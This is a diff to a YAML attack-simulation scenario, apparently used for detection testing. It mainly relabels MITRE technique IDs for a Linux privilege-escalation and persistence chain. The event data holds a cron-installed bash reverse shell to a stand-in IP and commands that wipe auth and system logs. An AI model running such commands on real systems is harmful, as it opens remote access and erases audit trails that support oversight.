@@ -6,19 +6,20 @@ description: >
   Simulates a compromised service account that performs system
   enumeration, exploits a kernel vulnerability for root access,
   creates a backdoor admin account, installs a cron-based reverse
-  shell for persistence, and covers tracks by clearing logs. Based
-  on PrintNightmare-style exploitation patterns.
+  shell for persistence, and covers tracks by clearing logs. Modeled
+  on local Linux kernel exploits such as Dirty COW (CVE-2016-5195).
 
 mitre_tactics:
   - TA0004
   - TA0003
   - TA0005
+  - TA0112
   - TA0007
 mitre_techniques:
   - T1068
   - T1136.001
-  - T1053.005
-  - T1070.002
+  - T1053.003
+  - T1685.006
 
 events:
   - delay_seconds: 1.0
@@ -231,7 +232,7 @@ events:
     parent_process: bash
     command_line: (crontab -l; echo "*/5 * * * * /bin/bash -c 'bash -i >& /dev/tcp/203.0.113.42/4444 0>&1'") | crontab -
     mitre_tactic: TA0003
-    mitre_technique: T1053.005
+    mitre_technique: T1053.003
 
   - delay_seconds: 2.0
     source_type: endpoint
@@ -259,8 +260,8 @@ events:
     parent_process: bash
     command_line: truncate -s 0 /var/log/auth.log
     file_path: /var/log/auth.log
-    mitre_tactic: TA0005
-    mitre_technique: T1070.002
+    mitre_tactic: TA0112
+    mitre_technique: T1685.006
 
   - delay_seconds: 1.0
     source_type: endpoint
@@ -274,8 +275,8 @@ events:
     parent_process: bash
     command_line: truncate -s 0 /var/log/syslog
     file_path: /var/log/syslog
-    mitre_tactic: TA0005
-    mitre_technique: T1070.002
+    mitre_tactic: TA0112
+    mitre_technique: T1685.006
 
   - delay_seconds: 5.0
     source_type: firewall
